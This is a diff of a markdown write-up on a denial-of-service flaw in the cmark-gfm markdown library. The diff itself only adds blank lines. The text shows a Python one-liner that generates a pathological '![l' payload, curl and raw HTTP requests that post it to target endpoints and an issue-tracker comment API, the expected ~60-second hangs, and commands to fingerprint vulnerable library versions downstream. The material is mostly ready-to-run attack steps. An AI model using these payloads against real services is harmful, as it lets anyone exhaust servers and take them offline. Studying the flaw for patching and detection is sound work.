@@ -41,11 +41,13 @@ At 100,000 repetitions, exhausts one CPU core for ~60 seconds. One request per C
 ### Example Requests and Responses
 
 **Generate payload:**
+
 ```python
 python3 -c 'print("![l" * 100000 + "\n")'
 ```
 
 **Safe incremental test (start small):**
+
 ```bash
 curl -X POST https://target.example.com/markdown \
   -H "Content-Type: application/json" \
@@ -54,6 +56,7 @@ curl -X POST https://target.example.com/markdown \
 ```
 
 **Full DoS payload:**
+
 ```
 POST /markdown HTTP/1.1
 Host: api.target.example.com
@@ -64,11 +67,13 @@ Content-Type: application/json
   "gfm": true
 }
 ```
+
 ```
 # Expected: hangs ~60 seconds, then 502/504 or connection timeout
 ```
 
 **Check auth requirement:**
+
 ```bash
 curl -s -o /dev/null -w "%{http_code}" \
   -X POST https://api.target.example.com/markdown \
@@ -78,6 +83,7 @@ curl -s -o /dev/null -w "%{http_code}" \
 ```
 
 **Check library version:**
+
 ```bash
 grep commonmarker Gemfile.lock
 strings /usr/local/lib/libcmark-gfm.so | grep "gfm\."
@@ -88,6 +94,7 @@ strings /usr/local/lib/libcmark-gfm.so | grep "gfm\."
 ## Variant 2: Supply Chain — Downstream Library Propagation
 
 cmark-gfm is embedded in:
+
 - **commonmarker** RubyGem (27M+ downloads) — wraps libcmark-gfm as native extension
 - **gomarkdown** (Go)
 - Haskell, Lua, Perl, Python, R cmark-gfm wrappers
@@ -104,6 +111,7 @@ cmark-gfm is embedded in:
 ### Example Requests and Responses
 
 **Identify via dependency manifest:**
+
 ```bash
 grep -r "commonmarker" Gemfile.lock
 grep -r "cmark\|gomarkdown\|goldmark" go.mod go.sum
@@ -111,6 +119,7 @@ grep -ri "cmark\|markdown" requirements.txt setup.cfg pyproject.toml
 ```
 
 **Probe issue tracker comment endpoint:**
+
 ```
 POST /api/v4/projects/1/issues/1/notes HTTP/1.1
 Host: target.example.com
@@ -121,11 +130,13 @@ Authorization: Bearer <token>
   "body": "![l![l![l![l![l... (100,000 repetitions)"
 }
 ```
+
 ```
 # Server renders markdown server-side before storing → request hangs ~60 seconds
 ```
 
 **Check vendored library:**
+
 ```bash
 find . -name "libcmark-gfm*" -o -name "cmark-gfm.h"
 strings libcmark-gfm.so | grep -E "0\.29\.|0\.28\."
